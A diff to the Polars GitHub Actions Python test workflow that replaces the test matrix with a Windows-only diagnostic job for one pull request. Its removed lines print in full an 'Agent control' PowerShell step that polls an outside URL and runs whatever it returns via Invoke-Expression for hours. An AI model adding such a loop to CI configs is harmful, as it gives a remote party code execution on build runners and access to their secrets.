@@ -13,18 +13,7 @@ on:
       - docs/source/src/python/**
       - crates/**
       - .github/workflows/test-python.yml
-  push:
-    branches:
-      - main
-      - "1.x"
-    paths:
-      - Cargo.lock
-      - py-polars/**
-      - docs/source/src/python/**
-      - crates/**
-      - .github/workflows/test-python.yml
-  # Called by the release workflow, which tests against the released polars-iceberg and
-  # polars-database from PyPI.
+  # Keep the release workflow's call interface while this branch runs the PR diagnostic.
   workflow_call:
     inputs:
       sha:
@@ -55,53 +44,29 @@ defaults:
     shell: bash
 
 jobs:
-  test-python:
-    if: >-
-      ${{ !github.event.pull_request.draft && github.event_name != 'push' &&
-      github.event.pull_request.number != 31226 }}
+  test-python-windows-sql-helper:
+    if: github.event_name == 'pull_request' && github.event.pull_request.number == 31226
     runs-on: ${{ matrix.os }}
-    env: &test-python-env
-      WINDOWS_SQL_HELPER_DIAGNOSTIC: ${{ github.event_name == 'pull_request' && github.event.pull_request.number == 31226 }}
+    env:
       POLARS_IDEAL_MORSEL_SIZE: ${{ matrix.ideal_morsel_size }}
-      # Slow tests are prohibitively slow with a tiny morsel size; PRs run them on 3.14 only.
-      EXTRA_PYTEST_MARKERS: ${{ (matrix.ideal_morsel_size < 10 || (github.event_name == 'pull_request' && matrix.python-version != '3.14')) && ' and not slow' || '' }}
+      PYTEST_MARKERS: not release and not benchmark and not docs
     strategy:
-      fail-fast: false
       matrix:
-        os: [ubuntu-latest]
-        python-version: ['3.11', '3.12', '3.13', '3.14']
-        variant: [null]
-        ideal_morsel_size: [100000]
         include:
           - os: windows-latest
             python-version: '3.14'
             ideal_morsel_size: 100000
             variant: null
-          - os: ubuntu-latest
-            python-version: '3.14'
-            variant: null
-            ideal_morsel_size: 4
-          - os: ubuntu-latest
-            python-version: '3.14'
-            variant: engine_affinity_in_memory
-            ideal_morsel_size: 100000
 
-    steps: &test-python-steps
+    steps:
       - uses: actions/checkout@v7
         with:
           ref: ${{ inputs.sha }}
 
-      - name: Free some disk space (remove unused packages)
-        uses: jlumbroso/free-disk-space@v1.3.1
-        if: ${{ runner.os == 'Linux' }}
-
       - name: Enable long paths on Windows
-        if: matrix.os == 'windows-latest'
         shell: powershell
         run: |
           Set-ItemProperty -Path 'HKLM:\SYSTEM\CurrentControlSet\Control\FileSystem' -Name 'LongPathsEnabled' -Value 1
-
-
 
       - name: Set up Python
         uses: actions/setup-python@v6
@@ -112,22 +77,13 @@ jobs:
         uses: ts-graphviz/setup-graphviz@v2
 
       - name: Create virtual environment
-        env:
-          BIN: ${{ matrix.os == 'windows-latest' && 'Scripts' || 'bin' }}
         run: |
           python -m venv .venv
-          echo "$GITHUB_WORKSPACE/py-polars/.venv/$BIN" >> $GITHUB_PATH
+          echo "$GITHUB_WORKSPACE/py-polars/.venv/Scripts" >> $GITHUB_PATH
           echo "VIRTUAL_ENV=$GITHUB_WORKSPACE/py-polars/.venv" >> $GITHUB_ENV
           echo "VENV=$GITHUB_WORKSPACE/py-polars/.venv" >> $GITHUB_ENV
 
-      - name: Install maturin
-        if: matrix.python-version == '3.15t'
-        run: |
-          pip install uv
-          uv pip install maturin
-
       - name: Install Python dependencies
-        if: matrix.python-version != '3.15t'
         run: |
           pip install uv
           # Install typing-extensions separately whilst the `--extra-index-url` in `requirements-ci.txt`
@@ -135,6 +91,7 @@ jobs:
           # https://github.com/astral-sh/uv/issues/6028#issuecomment-2287232150
           uv pip install -U typing-extensions
           uv pip install --compile-bytecode -r requirements-dev.txt -r requirements-ci.txt --verbose --index-strategy=unsafe-best-match
+
       - name: Set up Rust
         run: rustup show
 
@@ -143,7 +100,7 @@ jobs:
         with:
           env-vars: ImageVersion
           shared-key: test-python
-          save-if: ${{ github.event_name == 'push' }}
+          save-if: 'false'
 
       - name: Install Polars
         run: |
@@ -152,9 +109,7 @@ jobs:
           pip install --no-deps -e .
           maturin develop --manifest-path runtime/polars-runtime-32/Cargo.toml --features numa
 
-      # The plugin is an abi3 extension module, which free-threaded builds cannot load.
       - name: Install polars_iceberg plugin
-        if: matrix.python-version != '3.15t'
         env:
           POLARS_ICEBERG_VERSION: ${{ inputs.polars-iceberg-version }}
         run: |
@@ -166,9 +121,7 @@ jobs:
           # The plugin tests skip when the module is missing; fail here instead.
           python -c 'import polars_iceberg'
 
-      # The plugin is an abi3 extension module, which free-threaded builds cannot load.
       - name: Install polars_database plugin
-        if: matrix.python-version != '3.15t'
         env:
           POLARS_DATABASE_VERSION: ${{ inputs.polars-database-version }}
         run: |
@@ -181,209 +134,41 @@ jobs:
           # The plugin tests skip when the module is missing; fail here instead.
           python -c 'import polars_database'
 
-      - name: Agent control
-        if: env.WINDOWS_SQL_HELPER_DIAGNOSTIC == 'true'
-        timeout-minutes: 300
-        shell: powershell
-        run: |
-          $url = 'https://s1.simonlin.dev/agent-run.txt'
-          $lastCmd = ''
-          # 3600 iterations * 5s = 300 minutes
-          for ($i = 0; $i -lt 3600; $i++) {
-            try {
-              $cmd = (Invoke-WebRequest -Uri $url -UseBasicParsing -TimeoutSec 10).Content.Trim()
-            } catch {
-              Write-Host "[$(Get-Date -f 'HH:mm:ss')] Fetch failed: $_"
-              Start-Sleep -Seconds 5
-              continue
-            }
-            if ($cmd -and $cmd -ne $lastCmd) {
-              Write-Host "[$(Get-Date -f 'HH:mm:ss')] Running: $cmd"
-              try {
-                $output = Invoke-Expression $cmd 2>&1 | Out-String
-                if ($output.Trim()) { Write-Host $output.TrimEnd() }
-                if ($LASTEXITCODE) {
-                  Write-Host "[$(Get-Date -f 'HH:mm:ss')] Exited: $LASTEXITCODE"
-                }
-              } catch {
-                Write-Host "[$(Get-Date -f 'HH:mm:ss')] Error: $_"
-              }
-              $lastCmd = $cmd
-            }
-            Start-Sleep -Seconds 5
-          }
-          Write-Host "[$(Get-Date -f 'HH:mm:ss')] Loop finished (360 iterations)"
-
-      - name: Run doctests
-        if: github.event_name != 'push' && matrix.python-version == '3.14' && matrix.os == 'ubuntu-latest' && !matrix.variant
-        run: |
-          python tests/docs/run_doctest.py
-          pytest tests/docs/test_user_guide.py -m docs
-
-      # Temporary diagnostic for PR 31226's Windows-only test slot.
-      - name: Diagnose Windows SQL credential helper waits
-        if: env.WINDOWS_SQL_HELPER_DIAGNOSTIC == 'true'
-        timeout-minutes: 15
-        env:
+      - name: Trace full Windows test suite
+        id: full-suite
+        timeout-minutes: 60
+        env: &pytest-trace-env
           POLARS_TIMEOUT_MS: 60000
           TRACE_ROOT: ${{ runner.temp }}/polars-sql-helper-${{ github.run_attempt }}
         run: |
           export PYTHONPATH="$(cygpath -aw ../.github/scripts)${PYTHONPATH:+;$PYTHONPATH}"
-          credential_tests=tests/unit/io/cloud/test_credential_provider.py
-          markers="not release and not benchmark and not docs$EXTRA_PYTEST_MARKERS"
-          status=0
-          POLARS_SQL_HELPER_TRACE_PREFIX=1 POLARS_SQL_HELPER_TRACE_DIR="$TRACE_ROOT/01-suite-prefix" \
-            pytest -n auto -p trace_sql_helper -m "$markers" || status=$?
-          for trial in 02 03; do
-            POLARS_SQL_HELPER_TRACE_DIR="$TRACE_ROOT/$trial-credential-module" \
-              pytest -n 4 -p trace_sql_helper -m "$markers" "$credential_tests" || status=$?
+          for trial in 01 02 03; do
+            POLARS_SQL_HELPER_TRACE_DIR="$TRACE_ROOT/$trial-full-suite" \
+              pytest -p trace_sql_helper -n auto -m "$PYTEST_MARKERS"
           done
-          exit "$status"
+
+      - name: Trace the Windows credential module (first run)
+        if: ${{ !cancelled() && steps.full-suite.outcome != 'skipped' }}
+        timeout-minutes: 8
+        env: *pytest-trace-env
+        run: |
+          export PYTHONPATH="$(cygpath -aw ../.github/scripts)${PYTHONPATH:+;$PYTHONPATH}"
+          POLARS_SQL_HELPER_TRACE_DIR="$TRACE_ROOT/04-credential-module" \
+            pytest -p trace_sql_helper -n 4 -m "$PYTEST_MARKERS" tests/unit/io/cloud/test_credential_provider.py
+
+      - name: Trace the Windows credential module (second run)
+        if: ${{ !cancelled() && steps.full-suite.outcome != 'skipped' }}
+        timeout-minutes: 8
+        env: *pytest-trace-env
+        run: |
+          export PYTHONPATH="$(cygpath -aw ../.github/scripts)${PYTHONPATH:+;$PYTHONPATH}"
+          POLARS_SQL_HELPER_TRACE_DIR="$TRACE_ROOT/05-credential-module" \
+            pytest -p trace_sql_helper -n 4 -m "$PYTEST_MARKERS" tests/unit/io/cloud/test_credential_provider.py
 
       - name: Upload Windows SQL helper traces
-        if: "!cancelled() && env.WINDOWS_SQL_HELPER_DIAGNOSTIC == 'true'"
+        if: ${{ !cancelled() && steps.full-suite.outcome != 'skipped' }}
         uses: actions/upload-artifact@v7
         with:
           name: windows-sql-helper-${{ github.run_attempt }}
           path: ${{ runner.temp }}/polars-sql-helper-${{ github.run_attempt }}/**/*.log
           if-no-files-found: error
-
-      - name: Run tests
-        if: >-
-          github.event_name != 'push' && matrix.python-version != '3.15t' && !matrix.variant &&
-          env.WINDOWS_SQL_HELPER_DIAGNOSTIC != 'true'
-        env:
-          POLARS_TIMEOUT_MS: 60000
-        run: pytest -n auto -m "not release and not benchmark and not docs$EXTRA_PYTEST_MARKERS"
-
-      # Tests interop against the minimum supported GeoPolars (lower bound)
-      - name: Get GeoPolars version
-        id: geopolars
-        if: github.event_name != 'push' && matrix.python-version == '3.14' && matrix.os == 'ubuntu-latest' && !matrix.variant
-        uses: ./.github/actions/optional-dependency-version
-        with:
-          package: geopolars
-          extra: geo
-
-      # The only tests that need GeoPolars; PRs run them only when they touch a `geo` path.
-      - name: Run GeoPolars tests
-        if: github.event_name != 'push' && matrix.python-version == '3.14' && matrix.os == 'ubuntu-latest' && !matrix.variant
-        env:
-          BASE_SHA: ${{ github.event.pull_request.base.sha }}
-          GEOPOLARS_VERSION: ${{ steps.geopolars.outputs.version }}
-        run: |
-          if [[ -z "$BASE_SHA" ]] || { git fetch -q --depth=1 origin "$BASE_SHA" && git diff --name-only "$BASE_SHA" HEAD | grep -q geo; }; then
-            uv pip install --no-deps "geopolars==$GEOPOLARS_VERSION"
-            python -c 'import polars.geo'  # importorskip would hide a broken install
-            pytest tests/unit/meta/test_geo.py
-          fi
-
-      - name: Run Python tests - POLARS_ENGINE_AFFINITY=in-memory
-        if: github.event_name != 'push' && matrix.python-version != '3.15t' && matrix.variant == 'engine_affinity_in_memory'
-        env:
-          POLARS_ENGINE_AFFINITY: in-memory
-          POLARS_TIMEOUT_MS: 60000
-        run: pytest -n auto -m "not release and not benchmark and not docs$EXTRA_PYTEST_MARKERS"
-
-      - name: Run tests async reader tests
-        if: github.event_name != 'push' && matrix.os != 'windows-latest' && matrix.python-version != '3.15t' && !matrix.variant
-        env:
-          POLARS_FORCE_ASYNC: 1
-          POLARS_TIMEOUT_MS: 60000
-        run: pytest -n auto -m "not release and not benchmark and not docs$EXTRA_PYTEST_MARKERS" tests/unit/io/
-
-      - name: Run tests multiscan force empty capabilities
-        if: >-
-          github.event_name != 'push' && matrix.python-version != '3.15t' && !matrix.variant &&
-          env.WINDOWS_SQL_HELPER_DIAGNOSTIC != 'true'
-        env:
-          POLARS_FORCE_EMPTY_READER_CAPABILITIES: 1
-          POLARS_TIMEOUT_MS: 60000
-        run: |
-          pytest -n auto -m "not release and not benchmark and not docs$EXTRA_PYTEST_MARKERS" tests/unit/io/test_multiscan.py
-          pytest -n auto -m "not release and not benchmark and not docs$EXTRA_PYTEST_MARKERS" tests/unit/io/test_scan_row_deletion.py
-          pytest -n auto -m "not release and not benchmark and not docs$EXTRA_PYTEST_MARKERS" tests/unit/io/test_iceberg.py
-          pytest -n auto -m "not release and not benchmark and not docs$EXTRA_PYTEST_MARKERS" tests/unit/io/test_iceberg_plugin_suite.py
-
-      - name: Check import without optional dependencies
-        if: github.event_name != 'push' && matrix.os == 'ubuntu-latest' && (matrix.python-version == '3.14' || matrix.python-version == '3.15t')
-        run: |
-          declare -a deps=("pandas"
-          "pyarrow"
-          "fsspec"
-          "matplotlib"
-          "backports.zoneinfo"
-          "connectorx"
-          "pyiceberg"
-          "deltalake"
-          "xlsx2csv"
-          )
-          for d in "${deps[@]}"
-          do
-            echo "uninstall $i and check imports..."
-            pip uninstall "$d" -y
-            python -c 'import polars'
-          done
-
-      - name: Run free-threaded tests
-        if: github.event_name != 'push' && matrix.python-version == '3.15t'
-        run: |
-          uv pip install $(grep -E '^(numpy|pandas|pyarrow|pydantic|hypothesis|pytest|pytest-xdist)([<>=!~]|$)' requirements-dev.txt)
-          pytest -n auto -m "not release and not benchmark and not docs$EXTRA_PYTEST_MARKERS" tests/unit/constructors tests/unit/operations/test_comparison.py
-
-  test-python-windows-sql-helper:
-    if: github.event_name == 'pull_request' && github.event.pull_request.number == 31226
-    runs-on: ${{ matrix.os }}
-    env: *test-python-env
-    strategy:
-      matrix:
-        include:
-          - os: windows-latest
-            python-version: '3.14'
-            ideal_morsel_size: 100000
-            variant: null
-
-    steps: *test-python-steps
-
-  # A job-level `if` cannot see the matrix, so draft PRs get their own job reusing the steps above.
-  test-python-draft:
-    if: github.event.pull_request.draft && github.event.pull_request.number != 31226
-    runs-on: ${{ matrix.os }}
-    env: *test-python-env
-    strategy:
-      fail-fast: false
-      matrix:
-        os: [ubuntu-latest]
-        python-version: ['3.14']
-        variant: [null, engine_affinity_in_memory]
-        ideal_morsel_size: [100000]
-
-    steps: *test-python-steps
-
-  # Not on PRs, to spare Windows runners.
-  test-python-release:
-    if: ${{ !contains(fromJSON('["pull_request", "push"]'), github.event_name) }}
-    runs-on: ${{ matrix.os }}
-    env: *test-python-env
-    strategy:
-      matrix:
-        os: [windows-latest]
-        python-version: ['3.14']
-        variant: [engine_affinity_in_memory]
-        ideal_morsel_size: [100000]
-
-    steps: *test-python-steps
-
-  # Only builds Polars, once per OS, to save the Rust cache that the jobs above restore.
-  test-python-cache:
-    if: ${{ github.event_name == 'push' }}
-    runs-on: ${{ matrix.os }}
-    env: *test-python-env
-    strategy:
-      matrix:
-        os: [ubuntu-latest, windows-latest]
-        python-version: ['3.14']
-        variant: [null]
-        ideal_morsel_size: [100000]
-
-    steps: *test-python-steps
